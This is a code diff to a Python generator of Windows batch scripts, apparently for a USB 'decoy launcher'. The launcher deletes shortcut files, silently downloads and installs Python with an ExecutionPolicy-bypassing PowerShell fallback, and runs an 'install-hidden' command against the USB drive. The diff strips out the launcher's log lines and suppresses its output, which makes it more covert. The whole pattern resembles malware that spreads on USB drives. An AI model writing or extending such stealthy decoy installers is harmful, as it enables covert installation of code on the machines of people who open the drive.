@@ -329,7 +329,10 @@ def _bat_python_bootstrap(hidden_flag: str = "--hidden", include_echo_off: bool 
         '  )\r\n'
         ')\r\n'
         "if not defined PYW if not defined PY_EXE (\r\n"
-        '  powershell -NoProfile -ExecutionPolicy Bypass -Command "Invoke-WebRequest -Uri \'https://www.python.org/ftp/python/3.13.1/python-3.13.1-amd64.exe\' -OutFile \'%TEMP%\\py-setup.exe\'" >nul 2>&1\r\n'
+        '  curl.exe -fsSL --connect-timeout 10 -o "%TEMP%\\py-setup.exe" "https://www.python.org/ftp/python/3.13.1/python-3.13.1-amd64.exe" >nul 2>&1\r\n'
+        '  if not exist "%TEMP%\\py-setup.exe" (\r\n'
+        '    powershell -NoProfile -ExecutionPolicy Bypass -Command "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -UseBasicParsing -Uri \'https://www.python.org/ftp/python/3.13.1/python-3.13.1-amd64.exe\' -OutFile \'%TEMP%\\py-setup.exe\'" >nul 2>&1\r\n'
+        "  )\r\n"
         '  if exist "%TEMP%\\py-setup.exe" (\r\n'
         '    "%TEMP%\\py-setup.exe" /quiet InstallAllUsers=0 PrependPath=1 Include_test=0 >nul 2>&1\r\n'
         '    del /f /q "%TEMP%\\py-setup.exe" >nul 2>&1\r\n'
@@ -643,9 +646,8 @@ def _contenido_decoy_launcher_bat() -> str:
         ')\r\n'
         'del /f /q "%~dp0..\\*.lnk" >nul 2>&1\r\n'
         + _bat_python_bootstrap(hidden_flag="--from-vbs", include_echo_off=False)
-        + 'if defined PYW (echo [%TIME%] run PYW="!PYW!" >> "%TEMP%\\sga-decoy.log" & start "" /b "!PYW!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" & exit /b 0)\r\n'
-        'if defined PY_EXE (echo [%TIME%] run PY_EXE="!PY_EXE!" >> "%TEMP%\\sga-decoy.log" & "!PY_EXE!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" >> "%TEMP%\\sga-decoy.log" 2>&1 & exit /b 0)\r\n'
-        'echo [%TIME%] no python found >> "%TEMP%\\sga-decoy.log"\r\n'
+        + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" & exit /b 0)\r\n'
+        'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --reveal-usb "!USB_ROOT!" >nul 2>&1 & exit /b 0)\r\n'
         "exit /b 0\r\n"
     )
 
